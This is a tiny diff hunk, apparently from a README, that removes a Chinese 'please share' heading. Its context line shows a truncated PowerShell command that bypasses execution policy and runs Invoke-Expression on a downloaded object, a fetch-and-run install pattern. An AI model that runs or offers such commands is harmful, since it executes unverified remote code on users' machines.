@@ -246,6 +246,5 @@ powershell -ExecutionPolicy Bypass -Command "Invoke-Expression ((New-Object Syst
 
 <div align="center">
 
-## ༼ つ ◕_◕ ༽つ 请分享
 
 </div>
